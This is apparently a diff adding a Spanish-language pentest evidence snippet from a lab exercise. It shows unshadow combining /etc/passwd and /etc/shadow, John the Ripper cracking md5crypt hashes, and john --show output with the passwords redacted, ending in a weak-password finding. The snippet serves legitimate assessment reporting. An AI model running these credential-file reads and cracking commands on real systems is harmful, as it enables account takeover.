@@ -1,0 +1,12 @@
+# Post-explotacion — demostracion de debilidad de credenciales con John the Ripper
+# POLITICA DE EVIDENCIA: las contrasenas descifradas NO se incluyen (REDACTADO).
+# Se documenta unicamente el procedimiento y el numero de cuentas comprometidas.
+rootbash-3.2# unshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt     # ejecutado en lab
+# (fichero /tmp/unshadowed.txt NO incluido en la entrega por contener hashes)
+$ john --format=md5crypt /tmp/unshadowed.txt
+Loaded 7 password hashes with 7 different salts (md5crypt)
+$ john --show /tmp/unshadowed.txt
+root:<REDACTADO>:0:0:root:/root:/bin/bash
+msfadmin:<REDACTADO>:1000:1000:msfadmin,,,:/home/msfadmin:/bin/bash
+user:<REDACTADO>:1001:1001:just a user,111,,:/home/user:/bin/bash
+# 7 de 7 contrasenas descifradas en segundos -> politica de contrasenas muy debil (hallazgo).
